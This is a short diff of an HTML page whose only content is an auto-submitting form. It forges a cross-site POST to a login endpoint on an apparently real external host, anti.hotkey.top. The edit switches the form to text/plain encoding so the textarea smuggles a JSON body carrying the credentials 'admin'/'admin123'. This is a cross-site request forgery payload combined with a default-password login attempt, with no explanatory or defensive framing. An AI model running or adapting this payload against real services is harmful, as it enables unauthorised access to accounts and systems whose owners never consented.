@@ -1,12 +1,11 @@
-<!doctype html><meta charset=utf-8><title>q2</title>
+<!doctype html><meta charset=utf-8><title>q3</title>
 <body>
 <iframe name="f" id="f" style="width:600px;height:200px"></iframe>
-<form id="lf" method="POST" target="f" action="https://anti.hotkey.top/api/auth/login" accept-charset="utf-8">
+<form id="lf" method="POST" target="f" enctype="text/plain" action="https://anti.hotkey.top/api/auth/login" accept-charset="utf-8">
 <textarea name='{"username":"admin","password":"admin123","x":"'>"}</textarea>
 </form>
 <script>
-ld=function(){document.title='loaded '+Date.now()};
-f.addEventListener('load',ld);
+f.addEventListener('load',()=>{document.title='loaded '+Date.now()});
 lf.submit();
 setTimeout(()=>{document.title='done '+Date.now();},4000);
 </script>
